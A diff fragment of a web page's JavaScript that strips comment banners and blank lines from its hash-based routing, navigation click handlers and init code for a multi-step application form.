-/* ============================================================
-   ROUTING HANDLERS
-   ============================================================ */
 function handleRoute(){
   const { view, step } = parseRoute();
   if (view === 'home'){
@@ -1547,7 +1380,6 @@ function handleRoute(){
     updateSummary();
   }
 }
-
 async function navigateToApply(){
   await showPageLoader();
   history.replaceState(null, '', '#/apply/1');
@@ -1555,7 +1387,6 @@ async function navigateToApply(){
   clearStepData(1);
   goToStep(1, { updateHash: false });
 }
-
 $$('[data-nav="apply"]').forEach(el => {
   el.addEventListener('click', e => { e.preventDefault(); navigateToApply(); });
 });
@@ -1566,7 +1397,6 @@ $$('[data-nav="home"]').forEach(el => {
     setView('home');
   });
 });
-
 $$('[data-scroll]').forEach(el => {
   el.addEventListener('click', e => {
     e.preventDefault();
@@ -1576,12 +1406,8 @@ $$('[data-scroll]').forEach(el => {
     if (target) target.scrollIntoView({ behavior: 'smooth' });
   });
 });
-
 window.addEventListener('hashchange', handleRoute);
 
-/* ============================================================
-   INIT
-   ============================================================ */
 (function init(){
   bindAutoSave();
   handleRoute();
